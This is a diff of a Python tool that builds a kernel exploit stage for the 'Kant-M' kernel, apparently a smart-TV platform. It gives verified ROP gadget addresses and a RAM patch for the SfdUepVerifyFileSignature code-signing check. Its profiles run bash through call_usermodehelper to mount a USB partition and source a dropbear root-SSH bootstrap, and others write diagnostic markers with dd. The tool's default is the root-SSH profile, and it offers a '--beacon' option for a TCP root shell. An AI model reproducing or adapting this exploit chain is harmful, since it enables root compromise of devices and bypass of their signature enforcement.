@@ -1,21 +1,21 @@
 #!/usr/bin/env python3
 # SPDX-License-Identifier: AGPL-3.0-only
-# Kant-M2 adaptation; see docs/PROVENANCE.md.
-"""Build the fixed-cave kernel stage for the Kant-M2 (T-KTM2DEUC) kernel.
+# Kant-M adaptation; see docs/PROVENANCE.md.
+"""Build the fixed-cave kernel stage for the Kant-M (T-KTMAKUC) kernel.
 
-Kant-M2 chain addresses (all instruction-verified against
-inputs/kernel.bin, base 0xc0008000, and cross-checked via
-__ksymtab where the symbol is exported):
+Kant-M chain addresses (all instruction-verified against the shipped
+kernel.bin, base 0xc0008000, and cross-checked via __ksymtab where exported):
 
-    coherent     0xc001cba8  v7_coherent_kern_range
-    umh          0xc0039a78  call_usermodehelper
-    park         0xc04cc05c  schedule_timeout_uninterruptible
-    uep          0xc01cdecc  SfdUepVerifyFileSignature
-    ldm_ip       0xc04dde3c  ldm ip,{r2,r3,r4,r7,r8,sb,sl,sp,lr,pc}
-    copy_window  0xc010598c  mov r2,r4; mov r1,ip; mov r0,r6; blx r3
-    memcpy       0xc01fa720
-    save_r1      0xc00a5c44  str r1,[r4]; sub sp,fp,#0x1c; ldm ...
-    flush_wrapper 0xc0012954 add r1,r4,#0x1c; mov r0,r4; bl coherent; ...
+    coherent      0xc001bfbc  v7_coherent_kern_range
+    umh           0xc00389c4  call_usermodehelper
+    park          0xc0506f44  schedule_timeout_uninterruptible
+    uep           0xc0211c70  SfdUepVerifyFileSignature
+    ldm_ip        0xc051adec  ldm ip,{r2,r3,r4,r7,r8,sb,sl,sp,lr,pc}
+    trampoline    0xc0417e58  mov r6,r4; blx r9
+    copy_window   0xc0100904  mov r2,r5; mov r1,ip; mov r0,r6; blx r3
+    memcpy        0xc023e740
+    save_r1       0xc00a27b8  str r1,[r4]; sub sp,fp,#0x1c; ldm ...
+    flush_wrapper 0xc001254c  add r1,r4,#0x1c; mov r0,r4; bl coherent; ...
 
 This tool uses clang's integrated ARM assembler (no arm-none-eabi toolchain on
 this host) and extracts .text with pyelftools.
@@ -30,7 +30,7 @@ import struct
 import subprocess
 import tempfile
 
-# Proof command. Runs entirely on bash builtins so that the no-UEP profile
+# Proof command. Runs entirely on bash builtins so that a no-UEP profile
 # needs no unsigned executable: a UEP block would otherwise stop `sleep`,
 # `cat`, `mount` etc. It polls for up to 18 s because storaged may still be
 # mounting p2 when the trigger fires; `$SECONDS` and `read -t` are builtins.
@@ -49,22 +49,76 @@ PROOF_COMMAND = (
     "done"
 )
 
+# Minimal kernel command: mount the payload partition ourselves (the glob over
+# /opt/media/* found nothing, so storaged is not auto-mounting p2), then source
+# the dropbear bootstrap.  Kept short (overflow ~1.83 KB, no loop).
+DROPBEAR_COMMAND = (
+    "mkdir -p /mnt;mount /dev/sda2 /mnt 2>/dev/null;[ -r /mnt/stage1.sh ]&&. /mnt/stage1.sh"
+)
+
+DD_MARKER_COMMAND = (
+    "printf KANTKM-BASH-OK|/usr/bin/dd of=/dev/sda bs=1 seek=2048 "
+    "conv=notrunc,fsync 2>/dev/null"
+)
+
+# Diagnostic: dump kernel mount/partition state to the raw stick.  One small
+# signed command (overflow size in the same class as the working marker).
+DIAG_COMMAND = (
+    "printf KANTKM-Z-CMD|/usr/bin/dd of=/dev/sda bs=1 seek=2048 conv=notrunc,fsync 2>/dev/null;"
+    "cat /proc/mounts /proc/partitions|/usr/bin/dd of=/dev/sda bs=1 seek=4096 "
+    "conv=notrunc,fsync 2>/dev/null"
+)
+
+KANT_M_BASE = {
+    "coherent": 0xC001BFBC,
+    "umh": 0xC00389C4,
+    "park": 0xC0506F44,
+    "path": "/bin/bash",
+}
+
 PROFILES = {
-    "kant": {
-        "coherent": 0xC001CBA8,
-        "umh": 0xC0039A78,
-        "park": 0xC04CC05C,
+    "kant-m": {
+        **KANT_M_BASE,
         "uep": None,
-        "path": "/bin/bash",
         "command": PROOF_COMMAND,
     },
-    "kant-uep": {
-        "coherent": 0xC001CBA8,
-        "umh": 0xC0039A78,
-        "park": 0xC04CC05C,
-        "uep": 0xC01CDECC,
-        "path": "/bin/bash",
+    "kant-m-uep": {
+        **KANT_M_BASE,
+        "uep": 0xC0211C70,
         "command": PROOF_COMMAND,
+    },
+    # Validated SSH-root variant: patch UEP in RAM, mount p2, run stage1.sh.
+    "kant-m-dropbear": {
+        **KANT_M_BASE,
+        "uep": 0xC0211C70,
+        "command": DROPBEAR_COMMAND,
+    },
+    # Control for the instrumented command without the UEP patch: signed
+    # binaries still run, so markers A-C should appear if the payload fits.
+    "kant-m-dropbear-nouep": {
+        **KANT_M_BASE,
+        "uep": None,
+        "command": DROPBEAR_COMMAND,
+    },
+    # Diagnostic: userspace writes "KANTKM-BASH-OK" to offset 2048 of the stick
+    # via the signed /usr/bin/dd.  Appears iff the kernel chain reaches
+    # call_usermodehelper and bash, independent of p2 mounting.
+    "kant-m-marker": {
+        **KANT_M_BASE,
+        "uep": None,
+        "command": DD_MARKER_COMMAND,
+    },
+    # Diagnostic: same raw marker, but with the UEP gate patched first, to
+    # isolate a bad UEP patch from payload-size/command problems.
+    "kant-m-uepmarker": {
+        **KANT_M_BASE,
+        "uep": 0xC0211C70,
+        "command": DD_MARKER_COMMAND,
+    },
+    "kant-m-diag": {
+        **KANT_M_BASE,
+        "uep": None,
+        "command": DIAG_COMMAND,
     },
 }
 
@@ -168,7 +222,7 @@ def disasm(blob, base=0):
 
 def main():
     ap = argparse.ArgumentParser()
-    ap.add_argument("--profile", choices=PROFILES, required=True)
+    ap.add_argument("--profile", choices=PROFILES, default="kant-m-dropbear")
     ap.add_argument("--out", required=True)
     ap.add_argument("--beacon", help="optional targeted TCP root shell at HOST:PORT")
     ap.add_argument("--command", help="override the bash -c command string")
